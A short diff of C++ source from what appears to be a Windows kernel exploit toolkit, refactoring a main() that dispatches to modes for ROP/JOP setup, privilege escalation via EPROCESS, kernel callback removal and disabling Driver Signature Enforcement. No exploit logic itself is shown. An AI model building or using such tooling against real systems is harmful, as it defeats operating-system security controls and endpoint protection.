@@ -52,9 +52,6 @@ int main(int argc, char** argv) {
             eprocesslocation = ExploitKit->admineprocess(); // i dont need the return here  but I need the upgrade
         }
 
-
-
-
         string mode = argv[1];
         if (mode == "dummy") {
             ExploitKit->InitRop();
@@ -128,14 +125,14 @@ int main(int argc, char** argv) {
             ExploitKit->setupjop(target);
         }
         else if (mode == "key") {
-            RunHardwareDkomMonitor(driver, offsets);
+            ExploitKit->RunHardwareDkomMonitor();
         }
         else if (mode == "callback") {
-            removecallback(driver, offsets);
+            ExploitKit->removecallback();
         }
         else if (mode == "dse") {
             ExploitKit->InitDSE();
-            DisableDSE(driver, offsets);
+            ExploitKit->DisableDSE();
         }
         else if (mode == "exit") {
             driver.CleanUp();
